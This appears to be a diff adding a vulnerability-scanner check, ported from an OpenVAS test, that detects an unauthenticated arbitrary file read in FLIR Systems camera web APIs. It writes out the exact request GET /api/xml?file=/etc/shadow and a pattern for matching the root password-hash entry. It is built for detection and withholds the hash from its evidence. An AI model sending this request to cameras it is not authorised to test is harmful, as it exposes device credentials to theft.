@@ -1,0 +1,102 @@
+# FLIR Systems cameras — arbitrary file read through /api/xml?file=
+#
+# The web API of several FLIR Systems cameras serves any file of the device
+# through the file parameter of /api/xml, without login, and the web server runs as root: even
+# /etc/shadow can be downloaded. No CVE is assigned to this check.
+#
+# Detection (QoD 75): GET /api/xml?file=/etc/shadow must return a root entry of the shadow file
+# (root:<hash>:<days>:<min>:<max>:). A control request for a random absent file name in /etc through the same API
+# must NOT return one, which rules out services that answer every request with a shadow file. The
+# evidence never contains the password hash.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_flir_systems_camera_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control and an exact shadow-entry pattern.
+uid: 44dd3602-ad2e-467e-a385-cde7b0096174
+name: "FLIR Systems camera /api/xml arbitrary file read"
+description: |
+  Detects the unauthenticated arbitrary file read in the /api/xml interface of FLIR Systems cameras,
+  where the file parameter is opened as given and the web server runs with root rights.
+
+  The test requests /api/xml with file set to /etc/shadow and reports the finding when the reply holds
+  the root entry of that file. A control request for a random file name in /etc must not return such an
+  entry, which rules out services that answer every request the same way. Nothing is written on the
+  camera and the password hash is not copied into the result.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [flir, camera, embedded, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2017/gb_flir_systems_camera_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis-" + rand_hex(6) + ".conf" }
+    store_as: q
+
+  - id: init-shadow
+    action: set_var
+    var_name: shadow
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: shadow
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/api/xml?file=/etc/shadow"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: shadow
+
+  - id: ctl
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/api/xml?file=/etc/{{q.ctl}}"
+    condition: 'shadow.status == 200 && type_of(shadow.body) == "string" && ereg("root:[^:\\r\\n]*:[0-9]*:[0-9]*:[0-9]*:[0-9]*:[0-9]*:", shadow.body)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the shadow entry (a password hash) is never copied into the
+  # finding: the match below reads a plain boolean. Fail closed: the control must have answered and
+  # shown no shadow entry.
+  - id: check
+    action: script
+    store_as: res
+    condition: "shadow.status == 200"
+    code: |
+      let hit = type_of(shadow.body) == "string" && ereg("root:[^:\\r\\n]*:[0-9]*:[0-9]*:[0-9]*:[0-9]*:[0-9]*:", shadow.body);
+      let cbody = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: hit && ctl.status > 0 && !ereg("root:[^:\\r\\n]*:[0-9]*:[0-9]*:[0-9]*:[0-9]*:[0-9]*:", cbody) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "FLIR Systems camera /api/xml arbitrary file read"
+        description: "The file parameter of /api/xml on this camera returned the root entry of /etc/shadow without any login, while a random file name was not served as one: any file of the camera, including its password hashes, can be downloaded by anyone who can reach the web interface."
+        remediation: "Install the vendor firmware update that restricts the API, remove the camera from untrusted networks, restrict access to its web interface and change the device passwords after exposure."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /api/xml?file=/etc/shadow on port {{port}} returned the root entry of the shadow file; the control request for a random file did not"
+      stop: true
